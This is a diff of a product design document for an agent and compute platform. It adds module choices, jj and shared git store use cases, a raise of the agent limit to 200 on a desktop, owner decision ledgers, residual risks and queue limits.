 **Amended by the owner 2026-11-24 (QD-1254, the plan's reading).** Which modules may the compute tasks add that DESIGN-COMPUTE.md does not name: a BLS12-381 verifier, an XML-signature verifier, go-tpm, gorilla/websocket and x/image? *Answer:* All five, added at M11 in one change, CARCH-M11-02, each with its dependencies.yml row and its license read from its own files, so go.mod is edited once and the M15 tasks only import: github.com/cloudflare/circl for drand's BLS12-381 beacon signatures (§5.6; BSD-3, maintained, used by drand's own clients); github.com/russellhaering/goxmldsig for NVIDIA's XML-signed RIMs (§5.3; Apache-2.0); github.com/google/go-tpm for SVSM's vTPM quote check and credential activation (§11.7; Apache-2.0); gorilla/websocket, today an indirect requirement of sidecar, as a direct one for the evidence tunnel (§5.7); and golang.org/x/image, which server and sdk already require, for the gateway's WebP re-encoding (§8.5); the last two at the versions the other modules already select. Why: writing the BLS12-381 and XML-signature checks in-tree would mean owning a pairing implementation and an XML canonicalizer, large and subtle code; adding the M15 verifiers at M15 would edit go.mod again later. QD-1454 (§8.5) raises x/image past GO-2026-6222 in every repository at once, v0.44.0 allocating without bound as it decodes VP8L.
 
@@ -24240,6 +24811,11 @@ CO-39 asks that the design fully support the use cases. Each owner statement's u
 | CO-138 | hosted storage's retention reserved ahead; e.g. Dana on Compute Pro holds 200 GB and sees 9.86 credits reserved for retention; she deletes a 50 GB repo and lets her balance run out: its 7 days and the rest's 30 days after suspension are already paid, and the reserve comes back as the bytes go | §48.11 → `compute_reserve` kind 2 (§9.4, §9.9) → T7, ST3; TIER-23 to TIER-29 | supported |
 | CO-139 | the owner's answers on the retention reserve: each question decided, all nine as recommended; e.g. Sam on Pro keeps 20 GB hosted on credits and sees its 0.99 credits reserved, as a compute plan's would be | §48.11 → §48.21, §48.22 → T7, ST3; TIER-23 to TIER-29 | supported |
 | CO-140 | credits last a year from the last credit added; e.g. Sam buys 20 credits, gets mail at 30 and 7 days before their year is up, adds $5, and the year starts again; a year with nothing added, his free balance lapses, his enclave's reserved month and his storage reserve kept | §48.7 → `compute_account.credit_expire_time` (§9.4) → T7, T65; TIER-30 | supported |
+| CO-180 | jj evaluated, and stock jj supported beside git; e.g. Dana runs `ur jj setup` in her jj clone of `ur://acme/app`, pushes with `jj git push -c @`, amends and pushes again, and her unnamed change shows as open work | §52.3 → DESIGN §11.11's `git-remote-ur` → §52.5's scan → §36.13's Drop and Restore; JJ-5 to JJ-8 | supported on a desktop; `ur jj` itself waits for a bench (§52.4) |
+| CO-181 | `ur git` keeps a repo's history once; e.g. five agents clone one repo and the device holds its history packed once, each agent adding its own files | §13.4 → §52.2's store and its admission → §34.8's child worktrees; JJ-1 to JJ-4, JJ-9 to JJ-12 | supported; an executed drop reaches no real device's copies until its applier is wired (§52.2) |
+| CO-182 | the tools do shared work once and wait instead of failing; e.g. ten agents read one file and it is downloaded once, and a burst of thirty fetches all succeed | §53.2 to §53.6; MANY-2, MANY-4 to MANY-11 | supported in part: the log for tool calls, and 53.3's queues, are not yet joined (§53.12) |
+| CO-183 | 200 agents at work on one desktop, all in one run if the person's work asks for it | §53.7 → §34.8's backstop → §35.15's admission; MANY-14 | supported in part: the counts are built and no 200-agent test exists (§53.12) |
+| CO-184 | a long thread stays quick, its older text read from the session in EVS and not held in memory; e.g. Dana opens a week-old run on her phone, sees its newest end at once, and scrolls back a page at a time | §7.6's delivery → §24.5's copy → §24.6's pages → the app's thread; LONG-1 to LONG-4 | supported |
 | CO-143 | Own cloud and Cathedral as offered, with command access disclosed | §11.3, §11.10, §30.12, DESIGN-UI B10, DEC-9 | supported |
 | CO-144 | First-release choices for compute, mail and support | One sign-in mail choice, per-run cache salts and on-demand approvals → signed-host support with a durable outbox and human triage → independent provider gates and operator top-ups (§§4.7, 6.6, 10, 16.6, 24, 27–29) | SCOPE-1 through SCOPE-15. §19.2 retains the service and provider gates |
 | CO-145 | Version 1 scope at 2 December 2026 | Preserve membership and defer the twelve named tracks under §19 and Appendix H. Apply later specific decisions. | NOTICE-1, QD-1697 |
@@ -24247,7 +24823,7 @@ CO-39 asks that the design fully support the use cases. Each owner statement's u
 
 ## Appendix G. The owner's open decisions, by what they block
 
-Every question in Appendix B carries an answer, which stands as the design unless its decider overrides it (CO-14), and every decision in Appendix A stands unless the owner says otherwise. Of the questions whose decider is the owner, 1 is open and 95 more are confirmed in the question ledger, each as recommended (QD-1258 to QD-1365); the owner has already settled 176 others, in CO-31, CO-35, CO-40 to CO-43, CO-46, CO-48, CO-49, CO-51, CO-52, [owner decision 819](DESIGN.md#od-819), CO-71, CO-73, CO-74, CO-75, CO-79, CO-80, CO-82 to CO-85, CO-90, CO-94, CO-96, CO-98, CO-99, CO-101, CO-103, CO-106, CO-107, CO-109, CO-115, CO-116 and CO-117 (Q-CCTX-1, Q-CCTX-2, Q-CTRUST-3, Q-PROV-1, Q-PROV-2, Q-PROV-3, Q-PROV-5, Q-PROV-7, Q-PROV-10, Q-ATTEST-4, Q-ATTEST-5, Q-INFER-9, Q-INFER-10, Q-INFER-11, Q-INFER-13, Q-HARN-12, Q-HARN-14, Q-HARN-15, Q-HARN-16, Q-HARN-17, Q-HARN-18, Q-HARN-19, Q-HARN-20, Q-HARN-21, Q-BAL-1, Q-BAL-2, Q-BAL-3, Q-BAL-4, Q-BAL-5, Q-BAL-6, Q-BAL-13, Q-BAL-14, Q-BAL-15, Q-BAL-16, Q-GAMMA-1, Q-GAMMA-2, Q-GAMMA-3, Q-GAMMA-4, Q-ENC-4, Q-ENC-9, Q-ENC-10, Q-ENC-11, Q-CACL-2, Q-CACL-4, Q-CPHASE-1, Q-CPHASE-4, Q-CPHASE-5, Q-CPHASE-6, Q-SKILL-6, Q-SKILL-7, Q-SKILL-10, Q-SRCH-1, Q-SRCH-5, Q-SRCH-13, Q-SRCH-14, Q-SRCH-15, Q-FETCH-1, Q-MAILCAL-5, Q-MAILCAL-9, Q-MAILCAL-13, Q-CTXH-7, Q-CTXH-13, Q-CONN-2, Q-CONN-3, Q-CONN-5, Q-CONN-7, Q-LSTN-11, Q-SUP-1, Q-SUP-2, Q-SUP-3, Q-SUP-5, Q-SUP-6, Q-SUP-7, Q-SUP-8, Q-SUP-10, Q-PROG-1, Q-PROG-2, Q-PROG-3, Q-PROG-4, Q-PROG-5, Q-DUE-1, Q-DUE-3, Q-DUE-5, Q-DUE-7, Q-DUE-8, Q-DUE-10, Q-THR-1, Q-THR-2, Q-THR-3, Q-THR-4, Q-THR-7, Q-THR-8, Q-THR-12, Q-CTXH-10, Q-SCRUB-1, Q-SCRUB-2, Q-SCRUB-3, Q-SCRUB-4, Q-SCRUB-11, Q-SCRUB-17, Q-HUMAN-1, Q-HUMAN-2, Q-INST-1, Q-INST-2, Q-INST-3, Q-FILE-1, Q-OPEN-1, Q-CPHASE-2, Q-TEEP-1, Q-TEEP-2, Q-TEEP-3, Q-TEEP-4, Q-TEEP-9, Q-TEEP-10, Q-TEEP-11, Q-TEEP-13, Q-PICK-1, Q-PICK-2, Q-PICK-3, Q-PICK-4, Q-PICK-5, Q-PICK-6, Q-TMPL-1, Q-TMPL-2, Q-TMPL-3, Q-TMPL-4, Q-TMPL-5, Q-HSTR-1, Q-HSTR-2, Q-HSTR-3, Q-HSTR-4, Q-HSTR-5, Q-IMP-1, Q-IMP-2, Q-IMP-3, Q-IMP-4, Q-IMP-5, Q-IMP-6, Q-IMP-8, Q-IMP-25, Q-IMP-26, Q-IMP-28, Q-OVR-1, Q-UPD-1, Q-GPLAN-1, Q-FL-1, Q-FL-2, Q-FL-3, Q-FL-4, Q-FL-5, Q-INFER-6, Q-TEE-1, Q-TEE-2, Q-TEE-4 to Q-TEE-9, Q-TEE-11 to Q-TEE-13, Q-TEE-15, Q-TEE-16, Q-HARN-1, Q-HARN-4, Q-HIMP-1 to Q-HIMP-8, Q-HIMP-19, Q-HIMP-20). G.1 puts first the decisions that cost money, bind URnetwork to another company or are hard to undo, each with its options, the answer recommended and its price; G.2 indexes every open owner question by the first milestone or gate it blocks. Everything else stands unless the owner says otherwise.
+Every question in Appendix B carries an answer, which stands as the design unless its decider overrides it (CO-14), and every decision in Appendix A stands unless the owner says otherwise. Of the questions whose decider is the owner, 13 are open and 95 more are confirmed in the question ledger, each as recommended (QD-1258 to QD-1365); the owner has already settled 181 others, in CO-31, CO-35, CO-40 to CO-43, CO-46, CO-48, CO-49, CO-51, CO-52, [owner decision 819](DESIGN.md#od-819), CO-71, CO-73, CO-74, CO-75, CO-79, CO-80, CO-82 to CO-85, CO-90, CO-94, CO-96, CO-98, CO-99, CO-101, CO-103, CO-106, CO-107, CO-109, CO-115, CO-116, CO-117, CO-181 and CO-183 (Q-CCTX-1, Q-CCTX-2, Q-CTRUST-3, Q-PROV-1, Q-PROV-2, Q-PROV-3, Q-PROV-5, Q-PROV-7, Q-PROV-10, Q-ATTEST-4, Q-ATTEST-5, Q-INFER-9, Q-INFER-10, Q-INFER-11, Q-INFER-13, Q-HARN-12, Q-HARN-14, Q-HARN-15, Q-HARN-16, Q-HARN-17, Q-HARN-18, Q-HARN-19, Q-HARN-20, Q-HARN-21, Q-BAL-1, Q-BAL-2, Q-BAL-3, Q-BAL-4, Q-BAL-5, Q-BAL-6, Q-BAL-13, Q-BAL-14, Q-BAL-15, Q-BAL-16, Q-GAMMA-1, Q-GAMMA-2, Q-GAMMA-3, Q-GAMMA-4, Q-ENC-4, Q-ENC-9, Q-ENC-10, Q-ENC-11, Q-CACL-2, Q-CACL-4, Q-CPHASE-1, Q-CPHASE-4, Q-CPHASE-5, Q-CPHASE-6, Q-SKILL-6, Q-SKILL-7, Q-SKILL-10, Q-SRCH-1, Q-SRCH-5, Q-SRCH-13, Q-SRCH-14, Q-SRCH-15, Q-FETCH-1, Q-MAILCAL-5, Q-MAILCAL-9, Q-MAILCAL-13, Q-CTXH-7, Q-CTXH-13, Q-CONN-2, Q-CONN-3, Q-CONN-5, Q-CONN-7, Q-LSTN-11, Q-SUP-1, Q-SUP-2, Q-SUP-3, Q-SUP-5, Q-SUP-6, Q-SUP-7, Q-SUP-8, Q-SUP-10, Q-PROG-1, Q-PROG-2, Q-PROG-3, Q-PROG-4, Q-PROG-5, Q-DUE-1, Q-DUE-3, Q-DUE-5, Q-DUE-7, Q-DUE-8, Q-DUE-10, Q-THR-1, Q-THR-2, Q-THR-3, Q-THR-4, Q-THR-7, Q-THR-8, Q-THR-12, Q-CTXH-10, Q-SCRUB-1, Q-SCRUB-2, Q-SCRUB-3, Q-SCRUB-4, Q-SCRUB-11, Q-SCRUB-17, Q-HUMAN-1, Q-HUMAN-2, Q-INST-1, Q-INST-2, Q-INST-3, Q-FILE-1, Q-OPEN-1, Q-CPHASE-2, Q-TEEP-1, Q-TEEP-2, Q-TEEP-3, Q-TEEP-4, Q-TEEP-9, Q-TEEP-10, Q-TEEP-11, Q-TEEP-13, Q-PICK-1, Q-PICK-2, Q-PICK-3, Q-PICK-4, Q-PICK-5, Q-PICK-6, Q-TMPL-1, Q-TMPL-2, Q-TMPL-3, Q-TMPL-4, Q-TMPL-5, Q-HSTR-1, Q-HSTR-2, Q-HSTR-3, Q-HSTR-4, Q-HSTR-5, Q-IMP-1, Q-IMP-2, Q-IMP-3, Q-IMP-4, Q-IMP-5, Q-IMP-6, Q-IMP-8, Q-IMP-25, Q-IMP-26, Q-IMP-28, Q-OVR-1, Q-UPD-1, Q-GPLAN-1, Q-FL-1, Q-FL-2, Q-FL-3, Q-FL-4, Q-FL-5, Q-INFER-6, Q-TEE-1, Q-TEE-2, Q-TEE-4 to Q-TEE-9, Q-TEE-11 to Q-TEE-13, Q-TEE-15, Q-TEE-16, Q-HARN-1, Q-HARN-4, Q-HIMP-1 to Q-HIMP-8, Q-HIMP-19, Q-HIMP-20, Q-JJ-1, Q-JJ-2, Q-MANY-1, Q-MANY-7, Q-MANY-8). G.1 puts first the decisions that cost money, bind URnetwork to another company or are hard to undo, each with its options, the answer recommended and its price; G.2 indexes every open owner question by the first milestone or gate it blocks. Everything else stands unless the owner says otherwise.
 
 By CO-44 the owner let the recommended answers of the questions in G.2 stand, each to be changed only where the owner flags it; G.1's were all answered one by one (CO-42): each as recommended, but Q-CPHASE-4 (none of §19.7's deferrals taken) and Q-CONN-5 with Q-MAILCAL-9 (connections and mail shared with enclaves), which CO-43 then widened to an enclave's full access as its sponsor's device. §28's were answered one by one (CO-46): each as recommended, but Q-SUP-3 (the support conversation fully read by the platform, nothing in it sealed) and Q-SUP-10 (a hosted triage model, its provider named as a subprocessor). CO-47's were answered one by one (CO-48): Q-INFER-9 and Q-INFER-10 as recommended, but Q-INFER-13 (the browser's own local models, and the member's own devices remote harnesses that every app lists through the sdk) and Q-HARN-12 (ur.io fully like the apps, its page Worker a full member device and its chats in EVS); and CO-49 decided Q-INFER-11 (model files from the api, in chunks checked one by one). Then each question G.2 listed was answered in the question ledger as recommended, under the owner's standing acceptance of recommended options (QD-1258 to QD-1365, 2026-11-24; DESIGN-COMPUTE-AMENDMENTS.md kept them until the fold of 2026-12-15, QD-1834), and each is marked confirmed where it is asked: all but Q-BAL-16, which the owner decided otherwise (QD-1678, 2026-12-02; CO-103 in [DESIGN-SECOND-PASS.md](DESIGN-SECOND-PASS.md) entry 16), and Q-LSTN-12, which §26 added later.
 
@@ -24289,6 +24865,9 @@ In §19.3's build order; a question blocks the first milestone whose scope it sh
 | Blocks | Open owner questions |
 |---|---|
 | M13a's entry, and the listeners track | Q-LSTN-12 |
+| Nothing: built in the third pass with the recommended answer, each a setting or a small change to undo | Q-MANY-5, when a hook answers; Q-MANY-2, one run's fetches sharing a window; Q-JJ-3, stock jj supported officially; Q-JJ-5, jj's automatic snapshots; Q-JJ-7, `ur git worktree`; Q-JJ-8, how much history a phone keeps; Q-JJ-10, when a store leaves the device; Q-MANY-3, no pages shared across runs; Q-MANY-4, no searches shared; Q-MANY-6, how long a call waits |
+| `ur jj`, which waits for its bench | Q-JJ-4 |
+| Room on a desktop that mounts large repos, once evs's mirror is measured | Q-JJ-9 |
 
 ## Appendix H. Where this document changes the owner's earlier positions
 
@@ -24389,6 +24968,7 @@ Each row is a position the owner took or confirmed before, in DESIGN.md's number
 | The paired model is "the reviewer": "The ui should support reviewer pairing"; "The add reviewer ui" | UI-29, UI-31 (Q-UI-107) | that model is the mentor, as the picker and ur.io/cli say; "reviewer" names the independent check at delivery alone (§49) | CO-134 (Q-IREV-9, "Mentor = coach, reviewer = check (Recommended)") | §31.10, §40.7, §49.4; DESIGN-UI.md T28 |
 | No model reads a person's run unless the person chose it: "The person names it (Recommended)" | Q-AMP-4 (CO-59) | the independent reviewer is on by default for every program and every unattended run, `auto` within what the person agreed to, shown with its model in each setup, and the person turns it off; the mentor stays the person's to name | CO-134 (Q-IREV-7, "On for all unattended runs") | §31 Q-AMP-4, §49.9, §49.10; DESIGN-UI.md T14, T18, T49, T51, T69 |
 | D-TEE-8's per-run instance pin in the second pass: "All in second pass" | CO-116 (Q-TEE-16) | the pin is built before the merge and keeps its instance through idle gaps, the 10-idle-minute redraw dropped; the rest of entry 21 stays in the second pass | CO-137 (Q-CACHE-18, "Pin before the merge (Recommended)") | §6.6, §6.6.1, §50.6 |
+| At most 32 agents at work a run, or half its hosts' cores | §34, §35 (CO-67, CO-70; Q-PAR-9's answer) | on a desktop, 200 a run; elsewhere as before | CO-183 (Q-MANY-7, Q-MANY-8) | §34.8, §35.15, §53.7 |
 
 ## Appendix I. Residual risks the design accepts
 
@@ -24523,6 +25103,10 @@ The design accepts the residuals below. Each is stated where it arises; approvin
 | A longer cache lifetime keeps a prompt's cached state at a direct provider for up to an hour, or 12 hours | that provider | nothing new: it reads the prompt | the cached state, kept longer, where Settings allows it; Off enforces in-memory retention | §50.9 | CO-137 (Q-CACHE-15) |
 | The salt first costs short direct-path runs about 5 points of h | no one: a cost, not an attack | nothing | the public head written cold on each run | §50.10 | CO-137 (Q-CACHE-17, "Salt first; measure, decide later (Recommended)") |
 | A network adds bytes within an hour past what its balance can reserve | a network that uploads fast and stops paying | an upload within the hour before the recompute | at most one hour's uploads kept unreserved for up to 30 days; the transfer balance counts each upload | §48.11 | CO-138; the design (Q-TIER-29) |
+| A program with a shell on the device, as the person's own user, reads any object of a repo's shared store with stock git, and no run is tainted | an attached agent, or anything the person runs | nothing: one `git cat-file` | content other agents on the device fetched from that repo, untainted; before the store it had to find another agent's worktree | §52.2 | the design; another OS user or a container holds it |
+| A mount's git server answers any object of its bare repository by its id | whoever may already fetch from that mount | knowing the id | what `ur git` worktrees of that repo fetched, beside what the mount's branches reach | §52.2 | the design |
+| One run's fetches share a window, so the sites it reads can link them by its exit | those sites, together | nothing | that one device read them all within one run, which its own requests often show | §53.6 | the design (Q-MANY-2, not yet confirmed) |
+| A daemon that dies just after a hook's answer loses that event's entry | no one: an error, not an attack | nothing | one event missing from the record, the time down counted at the run's next start | §53.2 | the design (Q-MANY-5, not yet confirmed) |
 
 *Answers folded elsewhere that also amend this section:* QD-1411 (§6.5), QD-1412 (Appendix D).
 
@@ -24604,7 +25188,7 @@ Every wait in this design that holds an agent's or a person's work, a call, an a
 | K-30 | A person's confirmation: `enclave_stop`, or `agent_stop` of an agent the run didn't launch, from a tainted run; `harness_continue` | §7.5, §7.10, §11.11, §24.7 | the call, parked | the run's other work | 24 hours | expires unrun, as a message | person | changed: D-PAR-2 |
 | K-31 | Held versions: a tainted run's EVS versions kept from an enclave's agents' container | §7.8, §20.4 | the versions, never the agent, which reads the last version not held, marked `held` | the agent works on | none: the sponsor's release, which the agent may ask for | released by kind 24 (K-57) | approval | — |
 | K-32 | A child's end through `agent_wait`, including the internal wait for all isolated attempts | §7.9, §7.10, §31.11, §34.8 | the parent during one wait for the set | the children and the run's other agents | one timeout for the set, 10 minutes unless set | returns settled targets and cancels unfinished isolated attempts | agent | changed: D-PAR-6, QD-2222 |
-| K-33 | A launch past the run's backstop, 32 agents at work or half its hosts' logical cores, or an agent woken past it | §7.9, §20.7, §34.8, §35.15 | the child, queued | the parent and the other agents | a running agent's end; the run's end withdraws it | it starts, first-pass work first | agent | changed: D-PAR-6, Q-PAR-9 (was 8 a local Harness), D-DUE-9, D-DUE-16 |
+| K-33 | A launch past the run's backstop, 200 agents at work on a desktop, and elsewhere 32 or half its hosts' logical cores, or an agent woken past it | §7.9, §20.7, §34.8, §35.15 | the child, queued | the parent and the other agents | a running agent's end; the run's end withdraws it | it starts, first-pass work first | agent | changed: D-PAR-6, Q-PAR-9 (was 8 a local Harness), D-DUE-9, D-DUE-16, Q-MANY-8 |
 | K-34 | A prompt to an agent no link drives, an external harness's, by thread | §7.10, §20.9 | nothing of the caller's: the prompt waits in the thread | the caller goes on | none: that harness's next turn | — | session | — |
 | K-35 | A run for a busy attached session that queues: its sender picked Queue; Auto found it continues the session's work, or would write in the same folder; 2 extra sessions already run on the device; or the harness can start no second session | §7.12, §34.11 | the run request, queued | the asker goes on; the card says why, with "Start now instead" where that's possible | none: the session's current work; withdrawable until it starts | it starts | session | changed: D-PAR-11, Q-PAR-1 (CO-68) |
 | K-36 | An idle session reached by the fallback | §7.12 | the run request | the asker goes on | none: the session's next turn, which the asker is told | — | session | — |
@@ -24711,3 +25295,4 @@ Every wait in this design that holds an agent's or a person's work, a call, an a
 | K-138 | A batch-tier call waiting for its answer within its seller's stated window | §6.6.1 | that step's call | the run's steps that share no context with it; the run's other agents | the tier's window, or sooner where the run falls behind a steady pace to its deadline | canceled where the seller's API allows, and sent again on the interactive tier | provider | new: D-TEE-10 |
 | K-139 | An unattended run's outward action whose result failed its independent review after the retry, waiting for the person's answer on kind 31 | §49.8 | that action, parked (§34.6) | the run's other steps and agents; its result reported as not passed | 7 days | the action dropped and the run saying so; until then Needs you and a notification show it | person | new with the second pass: D-IREV-6 |
 | K-140 | A call that shares a prefix of 4,096 tokens or more with a call sent just before, waiting for that call's first token so it reads the cache | §50.7 | that call | the first call; the run's other work | the catalog's p95 time to first token for the prefix's size band, at most 30 s | the call sent at once, without the cache | device | new with the second pass: D-CACHE-11 |
+| K-143 | A network call's turn past a limit of its device: a rate of fetches, searches, service calls or calendar calls, or the 16 windows | §53.6 | the call | the run's other work | half the call's own timeout | refused, with a time to try again that differs for each caller; the refused call uses nothing | host | new: D-MANY-3 |
